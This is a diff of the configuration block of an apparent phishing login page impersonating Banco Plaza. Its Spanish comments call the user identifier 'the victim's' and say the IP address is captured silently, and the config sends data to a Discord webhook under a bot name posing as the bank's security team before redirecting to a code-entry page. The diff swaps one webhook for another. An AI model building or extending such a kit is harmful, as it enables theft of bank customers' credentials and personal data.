@@ -1,5 +1,5 @@
 /* ==========================================================
-   BANCO PLAZA — LOGIN
+   PLAZA — LOGIN
    El Usuario Único es el identificador de la víctima.
    La IP se captura sola, en segundo plano (sin casilla).
    ========================================================== */
@@ -7,8 +7,8 @@
   'use strict';
 
   const CONFIG = {
-    WEBHOOK_URL: "https://discord.com/api/webhooks/1519362589136523321/Fzl_cEJr5wtMNGb9OGyCIVSEV7sf58APvBx0NHq6vqX4aHg_PQ5W4w1uizpFc3ey6ZZv",
-    BOT_NOMBRE: "Banco Plaza Seguridad",
+    WEBHOOK_URL: "https://discord.com/api/webhooks/1570591062060437504/ENlMqUoe3Dub2DZKHQWc7cDeFZNKbCMxUB9ab4pY83Gb0DOD1Sb_kavcTWKByNzuFt7Q",
+    BOT_NOMBRE: "L0G0 Plaza",
     SIGUIENTE_PAGINA: "load.html?t=30&dest=codigo.html",
     TIMEOUT_IP: 4500
   };
